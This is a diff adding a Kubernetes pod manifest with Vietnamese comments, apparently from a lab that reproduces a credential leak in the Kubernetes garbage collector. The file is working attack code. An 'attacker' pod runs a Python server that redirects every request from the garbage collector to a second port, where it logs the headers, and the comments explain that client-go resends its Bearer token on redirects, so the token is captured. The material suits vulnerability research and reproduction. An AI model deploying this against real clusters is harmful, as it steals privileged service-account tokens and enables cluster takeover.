@@ -1,0 +1,68 @@
+# kubectl apply -f gc-lab-attacker.yaml
+
+# The attacker-controlled pod.
+#
+# Hai HTTP listener trong cùng một container:
+#   8080 - "backend proxy": nhận request từ garbage collector, 
+#                           phản hồi mọi request bằng mã 302 chuyển hướng sang port collector trên IP của pod,
+#                           tức là chuyển hướng sang host do attacker chọn.  
+#   8081 - "collector": nhận các request được chuyển hướng.
+#          client-go gán lại `Authorization: Bearer <token>` với mỗi request nó gửi (bao gồm cả redirect) 
+#          dẫn đến việc token bị rò rỉ.
+
+apiVersion: v1
+kind: Pod
+metadata:
+  name: attacker
+  namespace: gc-lab
+
+spec:
+  containers:
+    - name: listener
+      image: python:3.12-alpine
+      ports:
+      - name: proxy
+        containerPort: 8080
+      - name: collector
+        containerPort: 8081
+      env:
+        - name: POD_IP
+          valueFrom:
+            fieldRef:
+              fieldPath: status.podIP
+      command: ["python3", "-u", "-c"]
+      args:
+        - |
+          import os
+          from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+          from threading import Thread
+
+          class RedirectHandler(BaseHTTPRequestHandler):
+              def do_GET(self):
+                print("Thông tin nhận được ở port 8080:", flush=True)
+                print(self.requestline, flush=True)
+                print(self.headers, flush=True)
+                print("Bắt đầu Redirect...", flush=True)
+                self.send_response(302)
+                self.send_header("Location", f"http://{os.environ['POD_IP']}:8081/")
+                self.end_headers()
+
+          class TargetHandler(BaseHTTPRequestHandler):
+              def do_GET(self):
+                  print("Thông tin nhận được ở port 8081:", flush=True)
+                  print(self.requestline, flush=True)
+                  print(self.headers, flush=True)
+                  self.send_response(200)
+                  self.end_headers()
+
+          # Tạo server port 8081 trên mọi interface của pod, dùng TargetHandler xử lý request.
+          target_server = ThreadingHTTPServer(("0.0.0.0", 8081), TargetHandler)
+
+          # Chạy server port 8081 ở thread nền để chương trình tiếp tục chạy server port 8080.
+          Thread(target=target_server.serve_forever, daemon=True).start()
+
+          # In thông báo trạng thái; dòng này không mở port.
+          print("Dang cho request o cong 8080 va 8081...", flush=True)
+
+          # Chạy server port 8080 ở thread chính; serve_forever giữ chương trình hoạt động.
+          ThreadingHTTPServer(("0.0.0.0", 8080), RedirectHandler).serve_forever()
